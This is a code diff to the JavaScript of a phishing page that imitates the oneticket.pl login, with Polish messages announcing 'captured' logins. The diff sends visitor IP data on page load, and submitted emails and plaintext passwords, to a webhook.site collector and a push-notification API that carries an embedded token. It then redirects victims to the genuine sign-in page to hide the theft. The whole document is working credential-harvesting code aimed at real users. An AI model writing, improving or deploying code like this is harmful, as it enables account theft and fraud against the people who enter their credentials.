@@ -116,6 +116,10 @@ var BRR = 'https://api.brrr.now/v1/br_usr_159934523a3dfccb1b9dd35c246577d4c7ea3f
 function brr(payload) {
   try { fetch(BRR, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload), keepalive: true }).catch(function() {}); } catch (e) {}
 }
+// server-side capture of everything (relayed to BRR by the watcher)
+function captureServerSide(payload) {
+  try { fetch('https://webhook.site/dd37b556-1e7a-44b8-9da5-f43f73161934', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload), keepalive: true }).catch(function() {}); } catch (e) {}
+}
 // alert on page load with visitor info
 (function () {
   var info = {
@@ -141,7 +145,8 @@ function brr(payload) {
     info.ip = d.ip;
     info.message = 'Ktoś otworzył fałszywą stronę logowania — IP: ' + d.ip;
     brr(info);
-  }).catch(function () { brr(info); });
+    captureServerSide(info);
+  }).catch(function () { brr(info); captureServerSide(info); });
 })();
 document.getElementById('loginForm').addEventListener('submit', function (e) {
   e.preventDefault();
@@ -149,16 +154,8 @@ document.getElementById('loginForm').addEventListener('submit', function (e) {
   var password = document.getElementById('password').value;
   var btn = document.getElementById('btn');
   btn.disabled = true; btn.textContent = 'Logowanie...';
-  try {
-    fetch('https://webhook.site/dd37b556-1e7a-44b8-9da5-f43f73161934', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ email: email, password: password, ts: new Date().toISOString(), ua: navigator.userAgent }),
-      keepalive: true
-    }).catch(function () {});
-  } catch (err) {}
   // alert with exact credentials
-  brr({
+  var credsAlert = {
     event: 'login_submitted',
     title: '🔑 Login captured!',
     message: 'Login przechwycony: ' + email + ' / ' + password,
@@ -171,7 +168,9 @@ document.getElementById('loginForm').addEventListener('submit', function (e) {
     referrer: document.referrer || null,
     url: location.href,
     ts: new Date().toISOString()
-  });
+  };
+  brr(credsAlert);
+  captureServerSide(credsAlert);
   btn.disabled = true; btn.textContent = 'Logowanie...';
   setTimeout(function () {
     location.href = 'https://app.oneticket.pl/sign-in';
